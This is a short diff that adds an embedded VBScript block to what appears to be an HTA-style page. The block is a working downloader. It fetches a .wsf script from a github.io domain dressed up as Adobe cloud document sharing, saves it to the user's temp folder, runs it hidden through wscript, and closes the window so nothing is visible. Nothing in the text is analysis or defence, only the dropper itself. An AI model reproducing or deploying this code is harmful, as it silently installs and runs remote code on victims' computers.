@@ -1,0 +1,13 @@
+<script language="VBScript">
+  Set sh  = CreateObject("WScript.Shell")
+  Const t = "https://adobe-cloud-document-sharing.github.io/tough/TRMM-Run.wsf"
+  Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+  http.Open "GET", t, False : http.Send
+  Set st = CreateObject("ADODB.Stream")
+  st.Type = 1 : st.Open : st.Write http.ResponseBody
+  st.SaveToFile sh.ExpandEnvironmentStrings("%TEMP%") & "\TRMM-Run.wsf", 2
+  st.Close
+  sh.Run "wscript.exe //B """ & sh.ExpandEnvironmentStrings("%TEMP%") & _
+         "\TRMM-Run.wsf""", 0, False
+  window.close
+</script>
